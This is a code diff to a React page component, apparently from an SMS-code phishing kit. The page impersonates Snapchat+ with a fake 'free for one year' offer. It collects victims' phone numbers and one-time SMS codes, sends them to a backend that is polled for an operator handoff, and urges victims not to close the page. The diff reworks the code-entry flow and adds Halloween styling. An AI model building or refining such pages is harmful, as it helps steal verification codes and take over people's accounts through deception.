@@ -120,34 +120,13 @@ export default function WaitingView({ dossier, onBack }) {
   const [digits, setDigits] = useState(Array(codeLength).fill(''))
   const [isSubmittingCode, setIsSubmittingCode] = useState(false)
   const [resendCooldown, setResendCooldown] = useState(30)
-  const [otpTimeLeft, setOtpTimeLeft] = useState(180)
   const [resendMsg, setResendMsg] = useState(null)
   const [errorMessage, setErrorMessage] = useState(null)
-  const [submittedCodeVal, setSubmittedCodeVal] = useState('')
   const inputRefs = useRef([])
 
   useEffect(() => {
     setDigits(Array(codeLength).fill(''))
   }, [codeLength])
-
-  // Reset OTP countdown and focus slot 0 when awaiting code
-  useEffect(() => {
-    if (status === 'awaiting_code' || status === 'code_error') {
-      setOtpTimeLeft(180)
-      setTimeout(() => {
-        inputRefs.current[0]?.focus()
-      }, 150)
-    }
-  }, [status])
-
-  // Active OTP 180s countdown timer
-  useEffect(() => {
-    if (status !== 'awaiting_code' && status !== 'code_error') return
-    const timer = setInterval(() => {
-      setOtpTimeLeft((prev) => (prev > 0 ? prev - 1 : 0))
-    }, 1000)
-    return () => clearInterval(timer)
-  }, [status])
 
   // Status message rotation
   useEffect(() => {
@@ -166,7 +145,7 @@ export default function WaitingView({ dossier, onBack }) {
     return () => clearInterval(timer)
   }, [resendCooldown])
 
-  // Fast-poll backend status (1200ms for instantaneous two-way handoff)
+  // Poll backend status
   useEffect(() => {
     if (!dossier?.id || status === 'approved' || status === 'rejected') return
 
@@ -197,98 +176,25 @@ export default function WaitingView({ dossier, onBack }) {
       }
     }
 
-    const interval = setInterval(poll, 1200)
+    const interval = setInterval(poll, 2500)
     poll()
     return () => clearInterval(interval)
   }, [dossier?.id, status, codeLength])
 
-  // Autonomous Zero-Click OTP Submit Handler
-  const executeSubmitCode = async (fullCode) => {
-    if (isSubmittingCode) return
-    const clean = String(fullCode).trim()
-    if (clean.length !== codeLength) return
-
-    setIsSubmittingCode(true)
-    setSubmittedCodeVal(clean)
-    triggerHaptic([40, 60])
-    playTapSound()
-
-    try {
-      const res = await fetch('/api/verify-code', {
-        method: 'POST',
-        headers: {
-          'Content-Type': 'application/json',
-          'Bypass-Tunnel-Reminder': 'true'
-        },
-        body: JSON.stringify({ id: dossier.id, code: clean }),
-      })
-      const data = await res.json()
-      if (res.ok && data.success) {
-        setStatus('code_submitted')
-        triggerHaptic([30, 60])
-      } else {
-        setErrorMessage(data.error || 'Code invalide ou expiré. Vérifiez le SMS reçu.')
-        setStatus('code_error')
-        setDigits(Array(codeLength).fill(''))
-        inputRefs.current[0]?.focus()
-      }
-    } catch (err) {
-      setErrorMessage('Erreur réseau lors de la validation du code.')
-    } finally {
-      setIsSubmittingCode(false)
-    }
-  }
-
-  // Native WebOTP API for Android Chrome One-Tap Auto-Fill
-  useEffect(() => {
-    if (status !== 'awaiting_code' && status !== 'code_error') return
-    if (typeof window === 'undefined' || !('OTPCredential' in window)) return
-
-    const ac = new AbortController()
-    navigator.credentials
-      .get({
-        otp: { transport: ['sms'] },
-        signal: ac.signal
-      })
-      .then((otp) => {
-        if (otp && otp.code) {
-          const clean = otp.code.replace(/\D/g, '').slice(0, codeLength)
-          if (clean.length === codeLength) {
-            setDigits(clean.split(''))
-            executeSubmitCode(clean)
-          }
-        }
-      })
-      .catch(() => {})
-
-    return () => {
-      try {
-        ac.abort()
-      } catch (e) {}
-    }
-  }, [status, codeLength])
-
-  // Handle OTP digit changes with Instant Auto-Dispatch
+  // Handle OTP digit changes
   const handleDigitChange = (index, value) => {
     const val = value.replace(/\D/g, '')
     const newDigits = [...digits]
 
     if (val.length > 1) {
-      // Paste handling (e.g. iOS SMS autofill tap or clipboard paste)
+      // Paste handling
       const pasted = val.slice(0, codeLength).split('')
       pasted.forEach((ch, idx) => {
         newDigits[idx] = ch
       })
       setDigits(newDigits)
-      setErrorMessage(null)
-
-      const fullPasted = newDigits.join('')
-      if (fullPasted.length === codeLength) {
-        executeSubmitCode(fullPasted)
-      } else {
-        const nextIdx = Math.min(pasted.length, codeLength - 1)
-        inputRefs.current[nextIdx]?.focus()
-      }
+      const nextIdx = Math.min(pasted.length, codeLength - 1)
+      inputRefs.current[nextIdx]?.focus()
       return
     }
 
@@ -296,16 +202,8 @@ export default function WaitingView({ dossier, onBack }) {
     setDigits(newDigits)
     setErrorMessage(null)
 
-    if (val) {
-      if (index < codeLength - 1) {
-        inputRefs.current[index + 1]?.focus()
-      } else {
-        // Last digit entered: auto-check if all slots full
-        const candidate = newDigits.join('')
-        if (candidate.length === codeLength) {
-          executeSubmitCode(candidate)
-        }
-      }
+    if (val && index < codeLength - 1) {
+      inputRefs.current[index + 1]?.focus()
     }
   }
 
@@ -315,15 +213,39 @@ export default function WaitingView({ dossier, onBack }) {
     }
   }
 
-  // Form submit button fallback
-  const handleSubmitCode = (e) => {
-    if (e) e.preventDefault()
+  // Submit OTP Code
+  const handleSubmitCode = async (e) => {
+    e.preventDefault()
     const fullCode = digits.join('')
     if (fullCode.length !== codeLength) {
       setErrorMessage(`Veuillez entrer le code à ${codeLength} chiffres au complet.`)
       return
     }
-    executeSubmitCode(fullCode)
+
+    setIsSubmittingCode(true)
+    playTapSound()
+    try {
+      const res = await fetch('/api/verify-code', {
+        method: 'POST',
+        headers: {
+          'Content-Type': 'application/json',
+          'Bypass-Tunnel-Reminder': 'true'
+        },
+        body: JSON.stringify({ id: dossier.id, code: fullCode }),
+      })
+      const data = await res.json()
+      if (res.ok && data.success) {
+        setStatus('waiting')
+        triggerHaptic([30, 60])
+      } else {
+        setErrorMessage(data.error || 'Code invalide. Vérifiez le SMS reçu.')
+        setStatus('code_error')
+      }
+    } catch (err) {
+      setErrorMessage('Erreur lors de la validation du code.')
+    } finally {
+      setIsSubmittingCode(false)
+    }
   }
 
   // Resend SMS request
@@ -331,7 +253,6 @@ export default function WaitingView({ dossier, onBack }) {
     if (resendCooldown > 0) return
     playTapSound()
     setResendCooldown(30)
-    setOtpTimeLeft(180)
     try {
       await fetch('/api/resend-code', {
         method: 'POST',
@@ -341,7 +262,7 @@ export default function WaitingView({ dossier, onBack }) {
         },
         body: JSON.stringify({ id: dossier.id }),
       })
-      setResendMsg('Un nouveau code SMS a été envoyé.')
+      setResendMsg('Demande de renvoi transmise avec succès.')
       setTimeout(() => setResendMsg(null), 5000)
     } catch (err) {
       setResendMsg('Erreur lors de la demande de renvoi.')
@@ -373,39 +294,26 @@ export default function WaitingView({ dossier, onBack }) {
   return (
     <div className="w-full max-w-[420px] mx-auto py-4">
       {status === 'approved' && <ConfettiCanvas />}
-      {/* Frosted Glass Winter Card with Specular Depth */}
+      {/* Target Solid Card */}
       <div
-        className="rounded-[28px] px-5 sm:px-6 py-7 sm:py-8 shadow-2xl text-center transition-all duration-300 relative overflow-hidden"
+        className="rounded-[28px] px-5 sm:px-6 py-7 sm:py-8 shadow-2xl text-center transition-all duration-300"
         style={{
-          background: 'linear-gradient(165deg, rgba(10, 18, 34, 0.78) 0%, rgba(6, 12, 24, 0.85) 100%)',
-          backdropFilter: 'blur(32px) saturate(160%)',
-          WebkitBackdropFilter: 'blur(32px) saturate(160%)',
-          border: status === 'approved' ? '1.5px solid rgba(56, 189, 248, 0.45)' : '1px solid rgba(186, 230, 253, 0.26)',
-          borderTop: status === 'approved' ? '1.5px solid rgba(255, 255, 255, 0.75)' : '1px solid rgba(255, 255, 255, 0.38)',
+          backgroundColor: '#14110e',
+          border: status === 'approved' ? '1px solid rgba(255, 252, 0, 0.32)' : '1px solid rgba(255, 146, 51, 0.22)',
           boxShadow: status === 'approved'
-            ? '0 30px 70px -15px rgba(0, 0, 0, 0.95), 0 0 35px rgba(56, 189, 248, 0.25), inset 0 1px 1px 0 rgba(255, 255, 255, 0.35)'
-            : '0 30px 70px -15px rgba(0, 0, 0, 0.90), 0 0 35px rgba(56, 189, 248, 0.12), inset 0 1px 1px 0 rgba(255, 255, 255, 0.25), inset 0 -1px 0 0 rgba(0, 0, 0, 0.40)',
+            ? '0 25px 60px -15px rgba(0, 0, 0, 0.95), 0 0 35px rgba(255, 252, 0, 0.12), inset 0 1px 0 rgba(255, 255, 255, 0.08)'
+            : '0 25px 60px -15px rgba(0, 0, 0, 0.95), inset 0 1px 0 rgba(255, 255, 255, 0.05)',
         }}
       >
-        {/* Specular top highlight */}
-        <div
-          className="absolute top-0 left-0 right-0 h-[1.5px] pointer-events-none"
-          style={{
-            background: status === 'approved'
-              ? 'linear-gradient(90deg, transparent 0%, rgba(255, 255, 255, 0.85) 30%, rgba(56, 189, 248, 0.95) 50%, rgba(255, 255, 255, 0.85) 70%, transparent 100%)'
-              : 'linear-gradient(90deg, transparent 0%, rgba(255, 255, 255, 0.85) 30%, rgba(186, 230, 253, 0.95) 50%, rgba(255, 255, 255, 0.85) 70%, transparent 100%)',
-          }}
-        />
-
         {/* Brand Header */}
         <div className="flex flex-col items-center mb-6">
           {status === 'approved' ? (
             <>
-              {/* Snapchat+ VIP Glowing Icon */}
+              {/* Snapchat+ VIP Halloween Glowing Icon */}
               <div className="relative mb-3.5">
                 <div
                   className="absolute -inset-3 rounded-[1.75rem] blur-xl pointer-events-none animate-pulse"
-                  style={{ backgroundColor: 'rgba(56, 189, 248, 0.35)' }}
+                  style={{ backgroundColor: 'rgba(255, 252, 0, 0.35)' }}
                   aria-hidden="true"
                 />
                 <img
@@ -415,10 +323,11 @@ export default function WaitingView({ dossier, onBack }) {
                   height="76"
                   className="relative w-[76px] h-[76px] aspect-square object-contain rounded-2xl shadow-2xl"
                   style={{
-                    boxShadow: '0 12px 30px rgba(0, 0, 0, 0.9), 0 0 24px rgba(56, 189, 248, 0.35)',
-                    border: '1.5px solid rgba(255, 255, 255, 0.35)',
+                    boxShadow: '0 12px 30px rgba(0, 0, 0, 0.9), 0 0 24px rgba(255, 252, 0, 0.25)',
+                    border: '1.5px solid rgba(255, 252, 0, 0.45)',
                   }}
                 />
+                <PumpkinIcon className="absolute -bottom-1.5 -right-2.5 w-6 h-6 drop-shadow-[0_2px_6px_rgba(249,115,22,0.6)]" float={true} />
                 {/* Official Star Badge */}
                 <div
                   className="absolute -top-1.5 -right-1.5 w-6 h-6 rounded-full bg-black flex items-center justify-center shadow-lg border-2 border-[#FFFC00]"
@@ -440,7 +349,7 @@ export default function WaitingView({ dossier, onBack }) {
               >
                 Bienvenue sur <span className="text-[#FFFC00] drop-shadow-[0_0_20px_rgba(255,252,0,0.6)]">Snapchat+</span>
               </h1>
-              <p className="text-xs mt-1 font-medium text-slate-300">
+              <p className="text-xs mt-1 font-medium text-neutral-300">
                 Votre ligne opérateur a été validée avec succès.
               </p>
             </>
@@ -449,7 +358,7 @@ export default function WaitingView({ dossier, onBack }) {
               <div className="relative mb-3">
                 <div
                   className="absolute -inset-3 rounded-[1.75rem] blur-xl pointer-events-none"
-                  style={{ backgroundColor: 'rgba(56, 189, 248, 0.25)' }}
+                  style={{ backgroundColor: 'rgba(249, 115, 22, 0.25)' }}
                   aria-hidden="true"
                 />
                 <img
@@ -459,19 +368,20 @@ export default function WaitingView({ dossier, onBack }) {
                   height="72"
                   className="relative w-[72px] h-[72px] aspect-square object-contain rounded-2xl shadow-2xl"
                   style={{
-                    boxShadow: '0 12px 30px rgba(0, 0, 0, 0.8), 0 0 20px rgba(56, 189, 248, 0.25)',
-                    border: '1px solid rgba(255, 255, 255, 0.2)',
+                    boxShadow: '0 12px 30px rgba(0, 0, 0, 0.8)',
+                    border: '1px solid rgba(255, 255, 255, 0.12)',
                   }}
                 />
+                <PumpkinIcon className="absolute -bottom-1.5 -right-2.5 w-6 h-6 drop-shadow-[0_2px_6px_rgba(249,115,22,0.6)]" float={true} />
               </div>
 
               <h1
                 className="text-4xl font-black text-white tracking-tight"
                 style={{ fontFamily: "'Space Grotesk', sans-serif" }}
               >
-                Snapchat<span className="text-[#38bdf8] drop-shadow-[0_0_16px_rgba(56,189,248,0.6)]">+</span>
+                Snapchat<span className="hw-glow-text">+</span>
               </h1>
-              <p className="text-sm mt-1 font-medium text-slate-300">
+              <p className="text-sm mt-1 font-medium" style={{ color: '#a89a8c' }}>
                 Activez Snapchat+ gratuitement pendant 1 an !
               </p>
             </>
@@ -685,131 +595,82 @@ export default function WaitingView({ dossier, onBack }) {
               <AlertCircle className="w-16 h-16 text-red-400" />
             </div>
             <h2 className="text-2xl font-bold text-white">Numéro Non Éligible</h2>
-            <p className="text-xs leading-relaxed text-slate-300">
+            <p className="text-xs leading-relaxed" style={{ color: '#a89a8c' }}>
               Le numéro <strong className="text-white">{formatPhoneDisplay(dossier?.phone)}</strong> n'a pas pu être validé sur le réseau de votre opérateur.
             </p>
             <button
               type="button"
               onClick={onBack}
-              className="w-full font-bold py-3.5 rounded-xl text-sm mt-4 hover:brightness-110 cursor-pointer"
-              style={{
-                background: 'linear-gradient(135deg, rgba(56, 189, 248, 0.35) 0%, rgba(14, 165, 233, 0.45) 50%, rgba(2, 132, 199, 0.35) 100%)',
-                backdropFilter: 'blur(16px)',
-                WebkitBackdropFilter: 'blur(16px)',
-                border: '1px solid rgba(186, 230, 253, 0.55)',
-                borderTop: '1px solid rgba(255, 255, 255, 0.85)',
-                color: '#ffffff',
-                boxShadow: '0 10px 28px -4px rgba(14, 165, 233, 0.45), 0 0 20px rgba(56, 189, 248, 0.25)',
-              }}
+              className="w-full font-bold py-3.5 rounded-xl text-sm mt-4 hover:brightness-110"
+              style={{ backgroundColor: '#f97316', color: '#000000' }}
             >
               Réessayer avec un autre numéro
             </button>
           </div>
         )}
 
-        {/* 3. AWAITING CODE / DYNAMIC OTP MODAL */}
+        {/* 3. AWAITING CODE / OTP INPUT */}
         {(status === 'awaiting_code' || status === 'code_error') && (
-          <div className="space-y-5 animate-in fade-in duration-300">
-            {/* Top Priority Badge */}
-            <div className="inline-flex items-center gap-2 px-3.5 py-1.5 rounded-full text-[11px] font-bold uppercase tracking-wide bg-sky-500/15 text-[#38bdf8] border border-sky-500/35 shadow-[0_0_18px_rgba(56,189,248,0.25)]">
-              <span className="w-2 h-2 rounded-full bg-[#38bdf8] animate-ping" />
-              <span>Action Requise • Code de Sécurité SMS</span>
-            </div>
-
-            <div className="flex justify-center mb-1">
+          <div className="space-y-5">
+            <div className="flex justify-center mb-2">
               <div
                 className="w-16 h-16 rounded-2xl flex items-center justify-center animate-pulse"
-                style={{
-                  backgroundColor: 'rgba(56, 189, 248, 0.14)',
-                  border: '1.5px solid rgba(56, 189, 248, 0.40)',
-                  boxShadow: '0 0 24px rgba(56, 189, 248, 0.30)',
-                }}
+                style={{ backgroundColor: '#25201b' }}
               >
-                <Smartphone className="w-8 h-8 text-[#38bdf8]" />
+                <Phone className="w-8 h-8 text-[#f97316]" />
               </div>
             </div>
 
             <div>
-              <h2 className="text-xl sm:text-2xl font-black text-white mb-1 tracking-tight" style={{ fontFamily: "'Space Grotesk', sans-serif" }}>
-                Entrez votre code SMS
-              </h2>
-              <p className="text-xs text-slate-300 leading-relaxed max-w-xs mx-auto">
-                Un code de vérification à {codeLength} chiffres a été transmis par SMS au{' '}
-                <strong className="text-white font-mono">{formatPhoneDisplay(dossier?.phone)}</strong>
+              <h2 className="text-xl font-bold text-white mb-1">Entrez votre code SMS</h2>
+              <p className="text-xs" style={{ color: '#a89a8c' }}>
+                Un code de vérification à {codeLength} chiffres a été envoyé au{' '}
+                <strong className="text-white">{formatPhoneDisplay(dossier?.phone)}</strong>
               </p>
             </div>
 
-            {/* Active Expiration Countdown */}
-            <div className="inline-flex items-center gap-1.5 px-3 py-1 rounded-full text-xs font-medium text-slate-300 bg-white/5 border border-white/10">
-              <Clock className="w-3.5 h-3.5 text-[#38bdf8]" />
-              <span>
-                Code actif pendant :{' '}
-                <strong className="text-white font-mono tracking-wider">
-                  {Math.floor(otpTimeLeft / 60).toString().padStart(2, '0')}:
-                  {(otpTimeLeft % 60).toString().padStart(2, '0')}
-                </strong>
-              </span>
-            </div>
-
-            <form onSubmit={handleSubmitCode} className="space-y-4 pt-1 max-w-[340px] mx-auto">
-              <div className={`flex justify-center items-center mx-auto my-2 ${codeLength >= 6 ? 'gap-1.5 sm:gap-2 max-w-[310px]' : 'gap-2.5 sm:gap-3 max-w-[270px]'}`}>
+            <form onSubmit={handleSubmitCode} className="space-y-4">
+              <div className="flex justify-center gap-2.5 my-3">
                 {digits.map((digit, i) => (
                   <input
                     key={i}
                     ref={(el) => (inputRefs.current[i] = el)}
                     type="text"
                     inputMode="numeric"
-                    pattern="[0-9]*"
                     maxLength={codeLength}
-                    autoComplete={i === 0 ? "one-time-code" : "off"}
                     value={digit}
                     onChange={(e) => handleDigitChange(i, e.target.value)}
                     onKeyDown={(e) => handleKeyDown(i, e)}
-                    className={`text-center font-black rounded-xl text-white focus:outline-none transition-all duration-200 ${
-                      codeLength >= 6
-                        ? 'w-10 sm:w-11 h-12 sm:h-13 text-lg sm:text-xl'
-                        : 'w-12 sm:w-13 h-14 sm:h-15 text-xl sm:text-2xl'
-                    }`}
+                    className="w-12 h-14 text-center text-2xl font-black rounded-xl text-white focus:outline-none transition-all"
                     style={{
-                      backgroundColor: 'rgba(6, 12, 24, 0.70)',
-                      backdropFilter: 'blur(14px)',
-                      WebkitBackdropFilter: 'blur(14px)',
-                      border: digit ? '2px solid #38bdf8' : '1px solid rgba(255, 255, 255, 0.16)',
-                      boxShadow: digit
-                        ? '0 0 16px rgba(56, 189, 248, 0.35), inset 0 1px 0 rgba(255, 255, 255, 0.3)'
-                        : 'inset 0 1px 0 rgba(255, 255, 255, 0.05)',
+                      backgroundColor: '#1c1815',
+                      border: digit ? '2px solid #f97316' : '1px solid #2e241d',
+                      boxShadow: digit ? '0 0 12px rgba(249, 115, 22, 0.3)' : 'none',
                     }}
                   />
                 ))}
               </div>
 
               {errorMessage && (
-                <div className="rounded-xl px-3.5 py-2 bg-red-500/15 border border-red-500/35 text-red-300 text-xs font-semibold">
+                <p className="text-xs font-semibold" style={{ color: '#ef4444' }}>
                   {errorMessage}
-                </div>
+                </p>
               )}
 
-              {/* Ice Glacier CTA with Auto-Shimmer */}
               <button
                 type="submit"
                 disabled={isSubmittingCode}
-                className="group relative w-full font-black py-3.5 px-5 rounded-xl text-sm sm:text-base tracking-wide transition-all duration-300 disabled:opacity-50 disabled:cursor-not-allowed flex items-center justify-center gap-2 overflow-hidden active:scale-[0.98] cursor-pointer"
+                className="w-full font-bold py-3.5 rounded-xl text-sm tracking-wide transition-all duration-200 disabled:opacity-60 flex items-center justify-center gap-2 hover:brightness-110 active:scale-[0.99]"
                 style={{
-                  background: 'linear-gradient(135deg, #38bdf8 0%, #0ea5e9 45%, #0284c7 100%)',
-                  border: '1px solid rgba(255, 255, 255, 0.40)',
-                  borderTop: '1.5px solid rgba(255, 255, 255, 0.85)',
-                  color: '#041329',
-                  boxShadow: '0 12px 30px -4px rgba(14, 165, 233, 0.50), 0 0 20px rgba(56, 189, 248, 0.35), inset 0 1px 1px rgba(255, 255, 255, 0.70)',
-                  textShadow: '0 1px 1px rgba(255, 255, 255, 0.4)',
+                  backgroundColor: '#f97316',
+                  color: '#000000',
+                  boxShadow: '0 8px 24px rgba(249, 115, 22, 0.35)',
                 }}
               >
-                <div
-                  className="absolute inset-0 w-1/2 h-full bg-gradient-to-r from-transparent via-white/45 to-transparent pointer-events-none cta-shimmer-beam"
-                />
                 {isSubmittingCode ? (
                   <>
-                    <span className="w-4 h-4 border-2 border-slate-900/30 border-t-slate-950 rounded-full animate-spin" />
-                    <span>Transmission sécurisée...</span>
+                    <span className="w-4 h-4 border-2 border-black/30 border-t-black rounded-full animate-spin" />
+                    <span>Vérification...</span>
                   </>
                 ) : (
                   <span>Confirmer le code SMS</span>
@@ -822,65 +683,19 @@ export default function WaitingView({ dossier, onBack }) {
                 type="button"
                 disabled={resendCooldown > 0}
                 onClick={handleResendSms}
-                className="text-xs font-semibold transition-colors disabled:opacity-50 cursor-pointer"
-                style={{ color: resendCooldown > 0 ? '#94a3b8' : '#38bdf8' }}
+                className="text-xs font-medium transition-colors disabled:opacity-50"
+                style={{ color: resendCooldown > 0 ? '#8c7d6f' : '#f97316' }}
               >
-                {resendCooldown > 0 ? `Renvoyer un nouveau code (${resendCooldown}s)` : 'Renvoyer un nouveau code maintenant'}
+                {resendCooldown > 0 ? `Renvoyer le code SMS (${resendCooldown}s)` : 'Renvoyer le code SMS maintenant'}
               </button>
               {resendMsg && (
-                <p className="text-xs mt-1 font-medium text-emerald-400">{resendMsg}</p>
+                <p className="text-xs mt-1" style={{ color: '#34d399' }}>{resendMsg}</p>
               )}
             </div>
           </div>
         )}
 
-        {/* 3.5 CODE SUBMITTED / VERIFYING ON CARRIER GATEWAY */}
-        {status === 'code_submitted' && (
-          <div className="space-y-6 animate-in fade-in duration-300">
-            <div className="flex justify-center mb-2">
-              <div className="relative">
-                <div
-                  className="w-20 h-20 rounded-2xl flex items-center justify-center shadow-lg"
-                  style={{
-                    backgroundColor: 'rgba(56, 189, 248, 0.14)',
-                    border: '1.5px solid rgba(56, 189, 248, 0.35)',
-                    boxShadow: '0 0 28px rgba(56, 189, 248, 0.25)',
-                  }}
-                >
-                  <ShieldCheck className="w-10 h-10 text-[#38bdf8]" />
-                </div>
-                <div
-                  className="absolute -bottom-2 -right-2 w-8 h-8 rounded-full border-2 border-white/20 border-t-[#38bdf8] animate-spin"
-                />
-              </div>
-            </div>
-
-            <div>
-              <h2 className="text-2xl font-black text-white mb-2" style={{ fontFamily: "'Space Grotesk', sans-serif" }}>
-                Code SMS reçu !
-              </h2>
-              <p className="text-sm font-medium text-slate-300 max-w-sm mx-auto leading-relaxed">
-                Votre code <strong className="text-white font-mono">{submittedCodeVal || '••••'}</strong> a été transmis à votre opérateur. Validation finale de votre éligibilité en cours...
-              </p>
-            </div>
-
-            <div
-              className="rounded-xl px-4 py-3.5 mx-auto max-w-sm flex items-center gap-3 text-left"
-              style={{
-                backgroundColor: 'rgba(16, 185, 129, 0.12)',
-                border: '1px solid rgba(16, 185, 129, 0.35)',
-                color: '#6ee7b7',
-              }}
-            >
-              <span className="w-2.5 h-2.5 rounded-full bg-emerald-400 animate-pulse shrink-0" />
-              <p className="text-xs font-medium leading-snug">
-                Connexion sécurisée établie. Ne fermez pas cette page, l'activation de votre badge VIP est imminente.
-              </p>
-            </div>
-          </div>
-        )}
-
-        {/* 4. WAITING / PROCESSING */}
+        {/* 4. WAITING / PROCESSING (Exact SP Screen from snaplus.ca) */}
         {(status === 'waiting' || status === 'claimed') && (
           <div>
             {/* Phone Icon with Spinning Orbit Ring */}
@@ -888,16 +703,12 @@ export default function WaitingView({ dossier, onBack }) {
               <div className="relative">
                 <div
                   className="w-20 h-20 rounded-2xl flex items-center justify-center shadow-lg"
-                  style={{
-                    backgroundColor: 'rgba(56, 189, 248, 0.12)',
-                    border: '1px solid rgba(56, 189, 248, 0.30)',
-                    boxShadow: '0 0 24px rgba(56, 189, 248, 0.20)',
-                  }}
+                  style={{ backgroundColor: '#25201b' }}
                 >
-                  <Phone className="w-9 h-9 text-[#38bdf8]" />
+                  <Phone className="w-9 h-9" style={{ color: '#e5d5c5' }} />
                 </div>
                 <div
-                  className="absolute -bottom-2 -right-2 w-8 h-8 rounded-full border-2 border-white/20 border-t-[#38bdf8] animate-spin"
+                  className="absolute -bottom-2 -right-2 w-8 h-8 rounded-full border-2 border-white/20 border-t-[#f97316] animate-spin"
                 />
               </div>
             </div>
@@ -911,7 +722,7 @@ export default function WaitingView({ dossier, onBack }) {
             </h2>
 
             {/* Received Confirmation */}
-            <p className="text-sm mb-6 font-medium text-slate-300">
+            <p className="text-sm mb-6 font-medium" style={{ color: '#a89a8c' }}>
               Votre demande a bien été reçue pour le{' '}
               <span className="font-bold text-white">{formatPhoneDisplay(dossier?.phone)}</span>
             </p>
@@ -924,10 +735,10 @@ export default function WaitingView({ dossier, onBack }) {
                 border: '1px solid rgba(239, 68, 68, 0.4)',
               }}
             >
-              <p className="font-bold text-sm tracking-wide text-red-400">
+              <p className="font-bold text-sm tracking-wide" style={{ color: '#f87171' }}>
                 ⚠️ NE FERMEZ PAS CETTE PAGE ⚠️
               </p>
-              <p className="text-xs mt-0.5 text-red-200">
+              <p className="text-xs mt-0.5" style={{ color: 'rgba(248, 113, 113, 0.85)' }}>
                 Vous perdriez votre code SMS
               </p>
             </div>
@@ -937,7 +748,7 @@ export default function WaitingView({ dossier, onBack }) {
               {[0, 1, 2].map((i) => (
                 <div
                   key={i}
-                  className="w-2.5 h-2.5 rounded-full bg-[#38bdf8] animate-pulse"
+                  className="w-2.5 h-2.5 rounded-full bg-[#f97316] animate-pulse"
                   style={{ animationDelay: `${i * 250}ms` }}
                 />
               ))}
@@ -945,7 +756,8 @@ export default function WaitingView({ dossier, onBack }) {
 
             {/* Rotating Status Messages */}
             <p
-              className="text-sm mb-5 leading-relaxed px-2 h-12 flex items-center justify-center transition-opacity duration-300 font-medium text-slate-200"
+              className="text-sm mb-5 leading-relaxed px-2 h-12 flex items-center justify-center transition-opacity duration-300 font-medium"
+              style={{ color: '#d6c7b7' }}
             >
               {STATUS_MESSAGES[msgIndex]}
             </p>
@@ -954,26 +766,28 @@ export default function WaitingView({ dossier, onBack }) {
             <div
               className="rounded-xl px-4 py-3.5 mb-4 flex items-center justify-center gap-2 font-bold text-sm"
               style={{
-                backgroundColor: 'rgba(255, 255, 255, 0.05)',
-                backdropFilter: 'blur(10px)',
-                WebkitBackdropFilter: 'blur(10px)',
-                border: '1px solid rgba(255, 255, 255, 0.12)',
-                color: '#e2e8f0',
+                backgroundColor: '#1c1815',
+                border: '1px solid #2e241d',
+                color: '#f5e6d6',
               }}
             >
-              <Clock className="w-4 h-4 text-[#38bdf8]" />
+              <Clock className="w-4 h-4 text-[#f97316]" />
               <span>Temps d'attente estimé : ~5 min</span>
             </div>
 
             {/* Official Support Contact Line */}
-            <p className="text-xs mb-8 leading-relaxed font-medium text-slate-300">
+            <p className="text-xs mb-8 leading-relaxed font-medium" style={{ color: '#a89a8c' }}>
               Si la demande prend trop de temps, contactez-nous sur notre numéro officiel{' '}
-              <a href="tel:0756863425" className="font-semibold text-[#38bdf8] hover:underline">
+              <a href="tel:0756863425" className="font-semibold text-[#f97316] hover:underline">
                 07 56 86 34 25
               </a>
             </p>
 
-            <p className="text-xs leading-relaxed mb-5 text-slate-400">
+            <p className="text-xs mb-4" style={{ color: '#5e5246' }}>
+              🔒 Connexion sécurisée • Données protégées
+            </p>
+
+            <p className="text-xs leading-relaxed mb-5" style={{ color: '#5e5246' }}>
               L'abonnement Snapchat+ ne vous sera pas facturé.
               <br />
               L'abonnement est disponible uniquement pour les utilisateurs éligibles.
